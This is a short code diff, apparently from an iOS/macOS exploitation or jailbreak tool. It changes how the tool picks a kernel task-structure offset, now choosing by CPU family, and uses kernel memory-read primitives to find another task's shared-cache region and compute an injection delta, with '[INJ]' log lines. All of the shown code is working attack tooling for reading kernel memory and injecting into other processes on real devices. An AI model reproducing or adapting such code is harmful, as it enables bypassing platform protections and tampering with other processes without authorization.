@@ -579,8 +579,9 @@ static int bootstrap_main(void) {
     // Where the target has the system libraries: task -> shared region {.., base +0x38, first mapping +0x40}. The field is
     // checked on this app's own task first (its region must begin where this app's shared cache does).
     if (g_target) {
-        int mte = 0; size_t ml = sizeof mte; if (sysctlbyname("hw.optional.arm.FEAT_MTE", &mte, &ml, NULL, 0)) mte = 0;
-        size_t cl = 0; uint64_t own = (uint64_t)_dyld_get_shared_cache_range(&cl), at = mte ? 0x428 : 0x408, r[2] = {0}, t[2] = {0};
+        // 0x408 on A13 and A14 / M1, 0x428 from A15 on (14 kernels looked at, A13 ... A20 and M5)
+        uint32_t fam = 0; size_t ml = sizeof fam; sysctlbyname("hw.cpufamily", &fam, &ml, NULL, 0); int old = fam == 0x462504d2 || fam == 0x1b588bb3;
+        size_t cl = 0; uint64_t own = (uint64_t)_dyld_get_shared_cache_range(&cl), at = old ? 0x408 : 0x428, r[2] = {0}, t[2] = {0};
         uint64_t R = fc_strip(k64(g_task + at)), Q = 0; inj_delta = 0;
         if (kp_ok(R) && !kr(R + 0x38, r, 16) && r[0] + r[1] == own) { Q = fc_strip(k64(SBT + at)); if (kp_ok(Q) && ((Q ^ R) & 0x00ffffffffffffffull) && !kr(Q + 0x38, t, 16)) inj_delta = (int64_t)(t[0] + t[1] - own); }
         else { L(@"[INJ] shared region field not as expected (0x%llx: 0x%llx 0x%llx, cache 0x%llx)", R, r[0], r[1], own); }
